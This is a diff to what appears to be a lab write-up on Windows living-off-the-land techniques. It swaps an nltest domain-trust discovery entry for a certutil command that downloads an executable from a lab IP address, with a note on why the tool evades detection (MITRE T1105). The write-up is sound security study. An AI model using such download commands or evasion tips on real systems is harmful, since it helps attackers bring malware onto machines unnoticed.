@@ -160,13 +160,14 @@ wmic.exe is less likely to be monitored than PowerShell. It also doesn't use Pow
 
 **Command:**
 
-nltest /domain_trusts
+certutil -urlcache -f http://10.0.17.24:8001/missing.exe C:\temp\file.exe
 
 **Screenshot:**  
-<img width="685" height="71" alt="image" src="https://github.com/user-attachments/assets/4568cb3f-7a33-460a-a2dc-0e1075a8cf49" />
+<img width="844" height="67" alt="image" src="https://github.com/user-attachments/assets/a990bced-2a83-4210-a2d2-901072295c7c" />
 
+<img width="450" height="206" alt="image" src="https://github.com/user-attachments/assets/62345fb0-ebd6-442d-bc0b-f4a00b28a470" />
 
-**What the Output Reveals to an Attacker:**
-The output of the command shows all trusted domains on the system. In this case, the output shows that our system cannot find the remote server. This shows that the system is not joined to a domain, which would be useful information for an attacker.
+**Why this command evades detection:**
+certutil.exe is digitally signed by Microsoft, and is often used for legitimate purposes, meaning that it looks like legitimate traffic, even when an attacker is using it.
 
-**MITRE ATT&CK:** T1482 (Domain Trust Discovery)
+**MITRE ATT&CK:** T1105 (Ingress Tool Transfer)
